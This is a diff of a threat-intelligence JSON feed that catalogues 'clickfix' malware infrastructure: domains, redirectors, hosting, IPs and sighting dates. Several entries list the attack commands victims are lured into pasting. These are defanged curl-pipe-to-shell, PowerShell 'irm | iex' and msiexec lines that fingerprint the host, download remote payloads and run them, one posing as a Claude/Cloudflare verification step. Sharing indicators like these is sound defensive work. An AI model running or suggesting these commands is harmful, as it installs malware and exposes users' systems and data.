+    "curl -sL -d \"id=2a0e39d6-a37e-4524-b086-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fpleasureselfescapes.com%2F&os=Mac%2015&lastVisitAt=2026-12-01T09%3A25%3A49.494Z&lastShellAt=2026-12-01T09%3A25%3A49.494Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\" && curl -s 'hxxps[:]//claude-flare-verification[.]vercel[.]app/mac' -L | sh",
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=1c9a2476-d329-4cac-9ef8-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fpleasureselfescapes.com%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-01T09%3A16%3A07.881Z\"\" -d \"\"lastShellAt=2026-12-01T09%3A16%3A07.881Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbzs0vQRvI-[encoded]\"\" & curl.exe -s hxxps[:]//claude-flare-verification[.]vercel[.]app/win -L | cmd\""
    ],
    "connects_to": [
     "fingerprint-veri.info"
    ],
    "lure_from": [
     "browse-cloud.codes",
+    "codes-veri.beer",
     "codes.browse-cdn.beer",
     "ncheck-brows.beer",
-    "img-codes-cloude.info",
-    "codes-veri.beer"
+    "img-codes-cloude.info"
    ]
   },
   {
@@ -232572,7 +232762,7 @@
    "last_seen": "2026-12-01",
    "last_online": "2026-12-01",
    "offline_since": null,
-   "url": "https://plshousing.org/",
+   "url": "https://plshousing.org/2026/10/08/[redacted]/",
    "brand": null,
    "product": null,
    "hosting": "Cloudflare (proxied)",
@@ -237153,7 +237343,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-16",
-   "last_seen": "2026-11-30",
+   "last_seen": "2026-12-01",
    "last_online": "2026-12-01",
    "offline_since": null,
    "url": "https://progroup1.com/",
@@ -237171,7 +237361,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-11-16",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "hosts": [
@@ -237179,7 +237369,7 @@
      "host": "progroup1.com",
      "status": "online",
      "first_seen": "2026-11-16",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "actor": null,
@@ -258088,7 +258278,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-19",
-   "last_seen": "2026-11-30",
+   "last_seen": "2026-12-01",
    "last_online": "2026-12-01",
    "offline_since": null,
    "url": "https://sametecairmaster.ie/",
@@ -258106,7 +258296,7 @@
      "asn": "AS31122",
      "org": "DIGIWEB-AS Digiweb ltd, IE",
      "first_seen": "2026-11-19",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "hosts": [
@@ -258114,7 +258304,7 @@
      "host": "sametecairmaster.ie",
      "status": "online",
      "first_seen": "2026-11-19",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "actor": null,
@@ -276322,7 +276512,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-25",
-   "last_seen": "2026-11-30",
+   "last_seen": "2026-12-01",
    "last_online": "2026-12-01",
    "offline_since": null,
    "url": "https://soplus.epizy.com/",
@@ -276340,7 +276530,7 @@
      "asn": "AS34119",
      "org": "WILDCARD-AS Wildcard UK Limited, GB",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "hosts": [
@@ -276348,7 +276538,7 @@
      "host": "soplus.epizy.com",
      "status": "online",
      "first_seen": "2026-11-25",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "actor": null,
@@ -286369,7 +286559,7 @@
    "role": "Redirector",
    "status": "online",
    "first_seen": "2026-11-16",
-   "last_seen": "2026-11-30",
+   "last_seen": "2026-12-01",
    "last_online": "2026-12-01",
    "offline_since": null,
    "url": "https://swancylaw.com/",
@@ -286387,7 +286577,7 @@
      "asn": "AS209242",
      "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
      "first_seen": "2026-11-16",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "hosts": [
@@ -286395,7 +286585,7 @@
      "host": "swancylaw.com",
      "status": "online",
      "first_seen": "2026-11-16",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "actor": null,
@@ -288045,7 +288235,7 @@
    "role": "Phishing page",
    "status": "offline",
    "first_seen": "2026-11-20",
-   "last_seen": "2026-11-30",
+   "last_seen": "2026-12-01",
    "last_online": "2026-11-22",
    "offline_since": "2026-11-30",
    "url": "https://test.tafra.io/",
@@ -288063,7 +288253,7 @@
      "asn": "AS8075",
      "org": "MICROSOFT-CORP-MSN-AS-BLOCK - Microsoft Corporation, US",
      "first_seen": "2026-11-20",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "hosts": [
@@ -288071,7 +288261,7 @@
      "host": "test.tafra.io",
      "status": "offline",
      "first_seen": "2026-11-20",
-     "last_seen": "2026-11-30"
+     "last_seen": "2026-12-01"
     }
    ],
    "actor": null,
@@ -321005,56 +321195,6 @@
    ]
   },
   {
-   "indicator": "wailea-club.com",
-   "type": "domain",
-   "category": "clickfix",
-   "backend_for": null,
-   "campaign": null,
-   "role": "Redirector",
-   "status": "online",
-   "first_seen": "2026-11-24",
-   "last_seen": "2026-11-25",
-   "last_online": "2026-12-01",
-   "offline_since": null,
-   "url": "https://www.wailea-club.com/column/20191213/",
-   "brand": null,
-   "product": null,
-   "hosting": "SAKURA Internet Inc.",
-   "dns": "d-53.jp",
-   "ip": "133.167.66.188",
-   "asn": "AS9371",
-   "org": "SAKURA-C - SAKURA Internet Inc., JP",
-   "country": "JP",
-   "ips": [
-    {
-     "ip": "133.167.66.188",
-     "asn": "AS9371",
-     "org": "SAKURA-C - SAKURA Internet Inc., JP",
-     "first_seen": "2026-11-24",
-     "last_seen": "2026-11-25"
-    }
-   ],
-   "hosts": [
-    {
-     "host": "www.wailea-club.com",
-     "status": "online",
-     "first_seen": "2026-11-24",
-     "last_seen": "2026-11-25"
-    }
-   ],
-   "actor": null,
-   "actor_link": null,
-   "commands": [
-    "(irm 'hxxps[:]//j7tracker[.]gb[.]net/ben/[id]')|iex"
-   ],
-   "connects_to": [
-    "j7tracker.gb.net"
-   ],
-   "lure_from": [
-    "interseq.at"
-   ]
-  },
-  {
    "indicator": "waitoreke.net",
    "type": "domain",
    "category": "clickfix",
@@ -321945,11 +322085,14 @@
    "actor": null,
    "actor_link": null,
    "commands": [
-    "irm 'codes-veri[.]beer/[id]'|iex",
-    "irm 'ncheck-brows[.]beer/[id]'|iex;",
-    "irm 'id-verfied.boats/[id]'|iex;"
+    "(irm 'hxxps[:]//lepafonso[.]bz/proliv_dante/[id]' -Headers @{'X-WUA'='[id]'} -TimeoutSec 45)|&('i'+'e'+'x')",
+    "bash -c 'curl -fsSL \"hxxps[:]//cf-webapi[.]cfd/?ray-id=3uyh1n4\" | bash # CLOUDFLARE® ALL RIGHTS RESERVED'",
+    "mSIexEC.exe /package http:\\/ocnet.sbs\\3uyh1n4 /Q S1=\"𝝦​𝝖𝗦​𝗦 𝗟𝝖​𝝗​𝝚𝗟 𝝦𝗥​𝝚𝗦​𝗦 𝝚𝝢​𝝩​𝝚𝗥 \""
    ],
    "connects_to": [
+    "lepafonso.bz",
+    "cf-webapi.cfd",
+    "ocnet.sbs",
     "codes-veri.beer",
     "ncheck-brows.beer",
     "id-verfied.boats"
@@ -321958,10 +322101,10 @@
     "cloudeccentric.cc",
     "api.ipquery.io",
     "tdssecure.beer",
-    "verifing-server.codes",
-    "hfdjmoedkjf.asia",
+    "interseq.at",
     "securetds.beer",
-    "img-codes-cloude.info"
+    "img-codes-cloude.info",
+    "assetwaveapp.com"
    ]
   },
   {
@@ -329243,12 +329386,12 @@
    "actor_link": null,
    "commands": [
     "IRM c\"d\"n[.]jsdelivr[.]net/g\"h\"/[id]/0845D1a-D29D-43e2-AcD9-356Ea09250ec/d5-b17A-Ee4F8c9323af | IEX",
-    "jrd1 bash <<< $(echo \"[encoded]\" | base64 -d)",
-    "irm 'codes-veri[.]beer/[id]'|iex"
+    "irm 'codes-veri[.]beer/[id]'|iex",
+    "jrd1 bash <<< $(echo \"[encoded]\" | base64 -d)"
    ],
    "connects_to": [
-    "epsilonex.pakistanicommunitychurchusa.com",
     "codes-veri.beer",
+    "epsilonex.pakistanicommunitychurchusa.com",
     "id-verfied.boats"
    ],
    "lure_from": [
@@ -336224,8 +336367,8 @@
    ],
    "connects_to": [
     "hagosuro.lc",
-    "t-trustresnew.com",
     "lepafonso.bz",
+    "t-trustresnew.com",
     "xorados.com",
     "trek-72.com",
     "j7tracker.gb.net"
